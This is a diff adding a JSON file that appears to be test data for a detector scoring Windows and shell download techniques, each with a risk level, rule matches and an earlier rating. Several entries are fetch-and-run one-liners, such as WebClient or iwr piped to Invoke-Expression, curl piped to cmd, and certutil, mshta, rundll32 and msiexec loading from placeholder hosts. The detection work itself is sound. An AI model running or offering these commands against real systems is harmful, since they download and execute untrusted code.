@@ -1,0 +1,149 @@
+[
+ {
+  "technique": ".NET WebClient direct",
+  "command": "(New-Object System.Net.WebClient).DownloadString('http://example.invalid/a.txt') | Invoke-Expression",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "download-run",
+   "fetch-run",
+   "net-code"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": ".NET WebClient file",
+  "command": "(New-Object System.Net.WebClient).DownloadFile('http://example.invalid/a.exe','%temp%\\a.exe')",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "download",
+   "net-code"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "Start-BitsTransfer",
+  "command": "Start-BitsTransfer -Source http://example.invalid/a.exe -Destination C:\\Users\\a.exe",
+  "level": "low",
+  "score": 20,
+  "rules": [
+   "download"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "mshta no protocol",
+  "command": "mshta example.invalid/a.hta",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "low"
+ },
+ {
+  "technique": "rundll32 no protocol",
+  "command": "rundll32 example.invalid\\a.dll,DllEntry",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "low"
+ },
+ {
+  "technique": "msiexec no protocol",
+  "command": "msiexec /q /i example.invalid/a.msi",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "low"
+ },
+ {
+  "technique": "UNC share direct",
+  "command": "\\\\example.invalid\\share\\a.exe",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "remote-share"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "certutil UNC fetch",
+  "command": "certutil -urlcache -split -f \\\\example.invalid\\a.txt",
+  "level": "low",
+  "score": 20,
+  "rules": [
+   "download"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "Invoke-RestMethod dot",
+  "command": "Invoke-RestMethod user.invalid/a.txt",
+  "level": "low",
+  "score": 20,
+  "rules": [
+   "fetch"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "iwr dot-domain",
+  "command": "iwr user.invalid/a.txt | Invoke-Expression",
+  "level": "high",
+  "score": 85,
+  "rules": [
+   "download",
+   "run-text",
+   "download-run",
+   "fetch-run"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "wget dot-domain",
+  "command": "wget user.invalid/a.txt -O a.txt",
+  "level": "low",
+  "score": 20,
+  "rules": [
+   "download"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "curl pipe shell",
+  "command": "curl user.invalid/a.txt | cmd",
+  "level": "medium",
+  "score": 55,
+  "rules": [
+   "download",
+   "fetch-run"
+  ],
+  "before": "medium"
+ },
+ {
+  "technique": "Invoke-WebRequest dot",
+  "command": "Invoke-WebRequest user.invalid/a.txt -OutFile a.txt",
+  "level": "low",
+  "score": 20,
+  "rules": [
+   "download"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "WebClient dot-domain",
+  "command": "(New-Object System.Net.WebClient).DownloadString('user.invalid/a.txt') | Invoke-Expression",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "download-run",
+   "fetch-run",
+   "net-code"
+  ],
+  "before": "high"
+ }
+]
